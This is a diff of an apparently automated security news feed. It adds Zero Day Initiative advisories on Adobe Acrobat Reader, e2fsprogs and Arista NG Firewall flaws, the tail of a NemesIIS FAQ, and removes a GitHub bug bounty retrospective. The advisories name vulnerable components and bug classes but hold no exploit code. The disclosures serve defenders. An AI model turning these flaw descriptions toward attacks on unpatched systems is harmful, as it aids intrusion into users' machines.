+This vulnerability allows remote attackers to execute arbitrary code on affected installations of e2fsprogs. User interaction is required to exploit this vulnerability in that the target must open a malicious file.
+
+The specific flaw exists within the parsing of EA inodes. The issue results from the lack of proper validation of the length of user-supplied data prior to copying it to a heap-based buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+e2fsprogs has issued an update to correct this vulnerability. More details can be found at: https://github.com/tytso/e2fsprogs/commit/70f15ba5df0fd033e2c01b822282c52b494ff732
+
+Disclosure Timeline
+
+2026-08-12 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+### [ZDI-26-1250: Arista NG Firewall upload Command Injection Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1250/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Arista NG Firewall
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Arista NG Firewall. Authentication is required to exploit this vulnerability.
+
+The specific flaw exists within the upload endpoint. The issue results from the lack of proper validation of user-supplied data before using it to execute a system call. An attacker can leverage this vulnerability to execute code in the context of root.
+
+Additional Details
+
+Arista has issued an update to correct this vulnerability. More details can be found at: https://www.arista.com/en/support/advisories-notices/security-advisory/25285-security-advisory-0238
+
+Disclosure Timeline
+
+2026-03-20 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+### [ZDI-26-1249: Adobe Acrobat Reader DC JBIG2 File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1249/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of JBIG2 files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-08-25 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+### [ZDI-26-1248: Adobe Acrobat Reader DC JPEG2000 File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1248/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of JPEG2000 images. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-09-28 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+### [ZDI-26-1247: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1247/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-09-28 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
+### [ZDI-26-1246: Adobe Acrobat Reader DC Annotation Use-After-Free Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1246/)
+2026-12-10 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of Annotation objects. The issue results from the lack of validating the existence of an object prior to performing operations on the object. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-09-28 - Vulnerability reported to vendor
+
+2026-12-10 - Coordinated public release of advisory
+
 ### [Open Source Foundations Warn Against Sorona's Unauthorized Bug Bounty Programs](https://socket.dev/blog/sorona-bug-bounty?utm_medium=feed)
 2026-12-10 · Socket
 Evidence: first-party · single source · full text
@@ -26691,120 +27619,6 @@ Protection
 
 For the latest protection updates, please visit the Symantec Protection Bulletin for further information on NemesIIS and IIS2Bleed.
 
-### [12 years of the GitHub Security Bug Bounty program](https://blog.github.com/security/2026-12-10-12-years-of-the-github-security-bug-bounty-program/)
-2026-12-09 · GitHub Security Blog
-Evidence: first-party · single source · full text
-
-> For GitHub, these engagements put experienced researchers on new attack surfaces early, often before a feature is broadly available
-
-Every year, we celebrate the GitHub Security Bug Bounty program by highlighting impressive findings, the researchers behind them, rewards, community events, and more. This year marks 12 years of the GitHub Security Bug Bounty program, and it was one of our most eventful yet.
-
-The idea behind the program hasn't changed since we launched it in 2014: security researchers find and report vulnerabilities through our coordinated disclosure process, and we reward them for the significant effort that goes into uncovering those bugs. What has changed is the landscape around us. More researchers than ever are hunting on GitHub, AI is reshaping how research gets done, and submission volume continues to climb. In 2026, we made some big decisions to ensure our program remains worth researchers' time, and we're excited to share how it all played out.
-
-2026 highlights
-
-Here are some highlights from 2026 (January 1 – November 30):
-
-Awarded $967,280 in bounties, already surpassing our 2025 total of $756,278.
-
-Surpassed $7.2 million in total rewards through HackerOne since 2016.
-
-Received over 4,100 submissions across our public and VIP programs, more than double our total for all of 2025 (+119%), driven in part by the rise of AI-assisted research.
-
-Paid our highest single reward ever: $100,000.
-
-Raised the bar on report quality and shared responsibility.
-
-Restructured our program with a renewed VIP focus and a new pay table.
-
-Continued our VIP bounty engagements on new and upcoming features.
-
-Gave bounty.github.com a clearer in-scope and out-of-scope breakdown.
-
-Hosted our first researcher appreciation event at DEF CON and supported Glass Firewall 2026 in New York.
-
-Celebrated Cybersecurity Awareness Month with two researcher spotlights.
-
-Refreshed our bug bounty swag store.
-
-Our highest bounty ever
-
-In 2023, we set a program record with a $75,000 bounty. This year, we set a new record.
-
-On March 4, 2026, researchers at Wiz reported a critical remote code execution (RCE) vulnerability in the pipeline that processes git push operations, affecting github.com, GitHub Enterprise Cloud, and GitHub Enterprise Server. In under two hours, we validated the finding, deployed a fix to github.com, and launched a forensic investigation, which confirmed there was no exploitation. We shared the full story in Securing the git push pipeline: Responding to a critical remote code execution vulnerability, and the issue was assigned CVE-2026-3854.
-
-We awarded the Wiz team $100,000, the largest single reward in our program's history. This is exactly the kind of deep, high-impact research our program exists to reward, and we're grateful to the Wiz team for their partnership throughout the disclosure process.
-
-Raising the bar: Research in the AI era
-
-AI has changed how security research gets done. Used well, it helps researchers move faster, explore larger codebases, and dig deeper into complex features. But we also saw a sharp rise in submissions that were unverified, theoretical, or generated without a real understanding of the underlying issue, and each one takes time away from the reports that matter most.
-
-In May, we published Raising the bar: Quality, shared responsibility, and the future of GitHub's bug bounty program, where we clarified what makes a great report, where the shared responsibility boundaries lie, and how we reward low-risk findings. Our message to researchers is simple: use whatever tools help you do your best work, but validate your findings and demonstrate real impact. A clear, reproducible report with proven security impact will always stand out.
-
-The next chapter: A restructured program
-
-In July, we announced Next chapter: Restructuring GitHub's bug bounty program. After months of reflecting on our program, studying trends across the industry, and listening to researcher feedback, we made meaningful changes to how the program works.
-
-The biggest change is a renewed focus on our VIP program, including a new pay table with higher rewards for researchers who consistently deliver thoughtful, high-impact research. Our goal is a program where strong working relationships are built on more than a pay table: faster response times, clearer severity reasoning, and more direct engagement with our team.
-
-Interested in joining? Learn how to earn a VIP invite on our Bug Bounty FAQ.
-
-VIP bounty engagements
-
-This year, we continued inviting our VIP researchers to private engagements on new features ahead of their release.
-
-For GitHub, these engagements put experienced researchers on new attack surfaces early, often before a feature is broadly available. The engineers building those features gain direct insight into how researchers think and what they look for, and issues are fixed before they ever reach a wider audience.
-
-For researchers, these engagements offer early access to new features, a focused scope with less competition, direct contact with our team and the engineers behind each feature, and enhanced rewards for their findings.
-
-We look forward to bringing even more of these engagements to our VIP researcher community.
-
-A clearer scope
-
-A clear scope is one of the most valuable things a program can offer researchers. This year, we updated bounty.github.com with a clearer breakdown of what's in scope and out of scope, so researchers can focus their time where it counts.
-
-Community events
-
-We've always believed that great bounty programs are built on relationships, and nothing beats meeting our community in person.
-
-DEF CON: This year, the bug bounty team attended DEF CON in Las Vegas, where we hosted our first-ever GitHub researcher appreciation event at Meow Wolf. Around 40 researchers and Hubbers joined us for an evening of art, conversation, and swag. It was a fantastic opportunity to put faces to handles and hear directly from our community.
-
-Our very own @plutonianfern also joined program managers from across the industry at the DEF CON 34 Bug Bounty Village for the panel The Future of Bug Bounty: Program Manager Perspective. The panel explored how AI is changing bug bounty, from rising submission volumes and LLM-generated reports to new AI assets showing up in scope, and where the industry is headed next.
-
-Glass Firewall: We also partnered with friends across the industry for Glass Firewall 2026 in New York, a day of hands-on learning and community for women and people of marginalized genders exploring cybersecurity. Our team helped bring the event together, running an AI-assisted hacking session and a hands-on hardware workshop with soldering, Raspberry Pis, and a hardware CTF to help welcome more people into security research.
-
-Cybersecurity Awareness Month
-
-Every October, we celebrate Cybersecurity Awareness Month by spotlighting some of the talented researchers in our program. This year, we sat down with two of our VIP researchers to learn about their journeys, their methodologies, and how they use AI in their research:
-
-How one bug bounty researcher chooses the features they investigate, featuring @vaib25vicky
-
-How bug bounty sharpens one researcher's security skills, featuring @r31n
-
-Thank you to both researchers for sharing their stories with the community!
-
-A refreshed swag store
-
-We also refreshed our bug bounty swag store this year with some new items. Be sure to check it out!
-
-What's next
-
-We'll keep building on this year's changes, with a continued focus on the researcher experience, our VIP community, and showing up wherever our community gathers.
-
-Thank you!
-
-We continue to be amazed by the talent and creativity of our hacker community. Every submission to our bug bounty program is an opportunity to make GitHub, our products, and the broader developer community more secure.
-
-We encourage researchers of all experience levels to submit reports to our bug bounty program. For details on the program's scope, rules, and rewards, please visit our website.
-
-Thank you to every researcher who has participated in our program over the past 12 years.
-
-Happy hacking!
-
-Ready to start hacking? Explore our scope, rules, and rewards on the GitHub Security Bug Bounty site.
-
-The post 12 years of the GitHub Security Bug Bounty program appeared first on The GitHub Blog.
-
 ### [Kong MCP Flaw Let Attackers Steal Secrets via AI Coding Tools](https://www.infosecurity-magazine.com/news/kong-mcp-flaw-ai-coding-secrets/)
 2026-12-09 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -27425,10 +28239,6 @@ He explained that the vulnerability is an attractive target for attackers of eve
 
 The hard part will be finding all affected servers and being forced to rely on third-party applications to patch, Knott added.
 
-### [ARTEX and the Rise of Agentic AI Exploitation Frameworks](https://news.google.com/rss/articles/CBMinAFBVV95cUxOcXVsVUZSV0x3YzJEQ2pMMW80RkFNbFZYQ2pWT0o1WnE0VFJsTG13dlp2Rm0tdXp3SUpuN2FSVUhGT3BBTU1CVFhNMkJIakJrVTNubEc4N0FkejkyWFZ1TnRHYmNJYVJxbzFINnJJTWVOVE9nUGdxWlRHUGFKNHNHMGVtcmVrd3hoUEV0U1lKeHB5VmRmXzl4b1N3ZU0?oc=5)
-2026-12-09 · Google News: Trellix · Trellix
-Evidence: aggregator · aggregator only · no text
-
 ### [CVE-2026-142748 (NemesIIS): Frequently Asked Questions About Remote Code Execution in Microsoft IIS and ASP.NET Framework](https://www.tenable.com/blog/cve-2026-142748-nemesiis-faq-remote-code-execution-in-microsoft-iis-asp-net-framework)
 2026-12-09 · Tenable Cyber Exposure Alerts · Tenable
 Evidence: first-party · 35 sources · full text
@@ -27644,6 +28454,512 @@ Rotate any ASP.NET machine keys if CVE-2026-142748 exploitation occurs or is sus
 2 https[:]//www[.]slcyber[.]io/research/nemesiis
 
 3 https[:]//www[.]slcyber[.]io/research/nemesiis-writeup
+
+### [ZDI-26-1245: Adobe Acrobat Reader DC Annotation Use-After-Free Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1245/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of Annotation objects. The issue results from the lack of validating the existence of an object prior to performing operations on the object. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-09-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1244: Adobe Acrobat Reader DC Annotation Use-After-Free Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1244/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of Annotation objects. The issue results from the lack of validating the existence of an object prior to performing operations on the object. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-09-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1243: Adobe Acrobat Reader DC AGM Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1243/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of PDF files. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-09-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1242: Adobe Acrobat Reader DC PDF File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1242/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of PDF files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-09-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1241: Adobe Acrobat Reader DC PDF File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1241/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of PDF files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-02 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1240: Adobe Acrobat Reader DC Annotation Use-After-Free Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1240/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of Annotation objects. The issue results from the lack of validating the existence of an object prior to performing operations on the object. An attacker can leverage this vulnerability to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-23 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1239: Adobe Acrobat Reader DC MakeAccessible Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1239/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of page objects. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-23 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1238: Adobe Acrobat Reader DC MakeAccessible Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1238/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of page objects. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-23 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1237: Adobe Acrobat Reader DC JP2KLib JPEG2000 File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1237/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of JPEG2000 files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1236: Adobe Acrobat Reader DC AGM Matrix Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1236/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of Matrix transformation arrays. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1235: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1235/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a read before the start of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1234: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1234/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-28 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1233: Adobe Acrobat Reader DC Font Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1233/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of embedded fonts. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1232: Adobe Acrobat Reader DC JPEG Image Parsing Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1232/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of JPEG images. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1231: Adobe Acrobat Reader DC JP2KLib JPEG2000 File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1231/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of JPEG2000 files. The issue results from the lack of proper validation of user-supplied data, which can result in a write past the end of an allocated buffer. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1230: Adobe Acrobat Reader DC ACE Color Profile Handling Out-Of-Bounds Read Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1230/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of color profiles. The issue results from the lack of proper validation of user-supplied data, which can result in a read past the end of an allocated buffer. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current process.
+
+Additional Details
+
+Adobe has issued an update to correct this vulnerability. More details can be found at: https://www.adobe.com/trust/security/products/acrobat/apsb26-204.html
+
+Disclosure Timeline
+
+2026-10-29 - Vulnerability reported to vendor
+
+2026-12-09 - Coordinated public release of advisory
+
+### [ZDI-26-1229: Adobe Acrobat Reader DC JP2KLib JPEG2000 File Parsing Out-Of-Bounds Write Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1229/)
+2026-12-09 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Adobe Acrobat Reader DC. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
